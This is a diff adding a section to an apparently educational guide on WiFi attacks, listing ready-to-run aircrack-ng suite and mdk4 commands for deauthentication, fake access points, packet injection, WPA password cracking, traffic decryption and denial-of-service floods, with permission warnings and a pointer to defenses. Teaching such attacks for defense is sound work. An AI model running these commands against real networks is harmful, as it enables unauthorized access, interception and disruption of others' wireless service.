@@ -345,6 +345,84 @@ Big companies often do **not** use one shared password. Instead every person log
 
 ---
 
+## Case Two: the full toolbox
+
+Case One used just four tools. But the aircrack-ng suite is bigger than that, and each tool has its own job. Here is the whole kit on one page.
+
+<p align="center">
+  <img src="assets/aircrack-suite.svg" alt="A map of the whole aircrack-ng suite grouped by job: set up and see, attack, crack and read, and plumbing" width="840">
+</p>
+
+**The situation:** ExampleCorp's password turned out long and random, so Case One's cracking will never finish. The attacker changes plan. Now he wants to build a fake network, read traffic he already captured, and speed up his cracking for next time. Here is each tool with a real command.
+
+### Set up and see (the Case One pair)
+
+```bash
+sudo airmon-ng start wlan0          # monitor mode on
+sudo airodump-ng wlan0mon           # list and record
+```
+
+### Attack
+
+```bash
+# aireplay-ng has more than just deauth:
+sudo aireplay-ng --test wlan0mon                               # can I inject?
+sudo aireplay-ng -1 0 -a AA:BB:CC:DD:EE:FF wlan0mon            # fake a login, to stay "connected"
+sudo aireplay-ng -0 3 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon   # kick a device off
+
+# airbase-ng builds a fake access point (this is the Evil Twin's base):
+sudo airbase-ng -e "HOME-LAB" -c 6 wlan0mon                    # makes a fake "HOME-LAB" on channel 6
+
+# packetforge-ng crafts a custom packet to inject (classic WEP ARP forge):
+packetforge-ng -0 -a AA:BB:CC:DD:EE:FF -h 00:11:22:33:44:55 \
+  -k 255.255.255.255 -l 255.255.255.255 -y fragment.xor -w arp-request
+```
+
+### Crack and read
+
+```bash
+# aircrack-ng cracks the password from the recording:
+sudo aircrack-ng -w /usr/share/wordlists/rockyou.txt -b AA:BB:CC:DD:EE:FF lab-capture-01.cap
+
+# airdecap-ng unlocks a recording once you DO know the password, so you can read the traffic:
+airdecap-ng -e "HOME-LAB" -p "thewifipassword" lab-capture-01.cap
+
+# airolib-ng pre-builds tables so future WPA cracking is much faster:
+airolib-ng mydb --import essid essid.txt          # the network name
+airolib-ng mydb --import passwd rockyou.txt        # the word list
+airolib-ng mydb --batch                            # crunch the tables once
+aircrack-ng -r mydb lab-capture-01.cap             # then crack using them
+```
+
+### Plumbing (the extras you will rarely touch)
+
+```bash
+sudo airtun-ng -a AA:BB:CC:DD:EE:FF -p "thewifipassword" wlan0mon   # a virtual cable to watch decrypted traffic live
+sudo airserv-ng -d wlan0mon -p 666                                  # share this one card with other tools over the network
+sudo besside-ng -b AA:BB:CC:DD:EE:FF wlan0mon                       # does the whole attack on its own
+```
+
+### mdk4: the disruption kit
+
+**The situation:** now the attacker is hired to test how well the office WiFi holds up when someone tries to jam it. `mdk4` is the stress tool. Every mode below is a denial-of-service, so again: **own gear or written permission only.**
+
+<p align="center">
+  <img src="assets/mdk4-modes.svg" alt="The main mdk4 attack modes: deauth, auth flood, beacon flood, probe, Michael TKIP, and WIDS confusion" width="840">
+</p>
+
+```bash
+sudo mdk4 wlan0mon d -b blacklist.txt -c 6         # d: knock a whole list of devices off
+sudo mdk4 wlan0mon a -a AA:BB:CC:DD:EE:FF          # a: flood the router with fake logins
+sudo mdk4 wlan0mon b -c 6                           # b: spam fake network names
+sudo mdk4 wlan0mon p -t AA:BB:CC:DD:EE:FF -f ssid-list.txt   # p: uncover a hidden network name
+sudo mdk4 wlan0mon m -t AA:BB:CC:DD:EE:FF          # m: freeze an old TKIP router
+sudo mdk4 wlan0mon w -e "HOME-LAB" -c 6            # w: confuse WiFi intrusion detection
+```
+
+Every one of these is beaten by **Protected Management Frames (802.11w)**, which is covered next.
+
+---
+
 ## Blue team: how to shut every one of these down
 
 <a id="blue-team"></a>
